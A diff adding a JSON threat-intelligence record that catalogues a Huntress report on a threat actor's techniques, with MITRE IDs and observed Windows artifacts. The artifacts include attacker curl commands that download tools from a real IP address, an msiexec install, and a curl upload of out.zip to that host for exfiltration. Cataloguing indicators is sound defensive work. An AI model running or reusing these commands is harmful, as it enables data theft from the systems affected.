@@ -1,0 +1,62 @@
+{
+ "id": "2023-12-14-huntress-curling-for-data-a-dive-into-a-threat-actors-malicious-ttps",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Curling for Data: A Dive into a Threat Actor's Malicious TTPs | Huntress",
+ "url": "https://www.huntress.com/blog/curling-for-data-a-dive-into-a-threat-actors-malicious-ttps",
+ "published": "2023-12-14",
+ "summary": "Huntress analysts recently observed a novel set of tactics, techniques, and procedures used by a threat actor for data collection and exfiltration.",
+ "techniques": [
+  "T1105",
+  "T1059.001",
+  "T1059.003",
+  "T1078",
+  "T1003.001",
+  "T1560",
+  "T1048.003"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -v -o Dokan_x64.msi.zip http://193.149.176.90/Dokan_x64.msi.zip",
+   "program": "curl.exe",
+   "section": "File Download/Infiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -v -o MemProcFS.zip http://193.149.176.90/MemProcFS.zip",
+   "program": "curl.exe",
+   "section": "File Download/Infiltration"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\msiexec.exe",
+   "section": "File Download/Infiltration"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\Public\\Dokan_x64.msi\\Dokan_x64.msi",
+   "section": "File Download/Infiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\msiexec.exe\" /i \"C:\\Users\\Public\\Dokan_x64.msi\\Dokan_x64.msi\"",
+   "program": "msiexec.exe",
+   "section": "File Download/Infiltration"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -v -T out.zip http://193.149.176.90/out.zip",
+   "program": "curl.exe",
+   "section": "Data Exfiltration In The Wild"
+  }
+ ]
+}
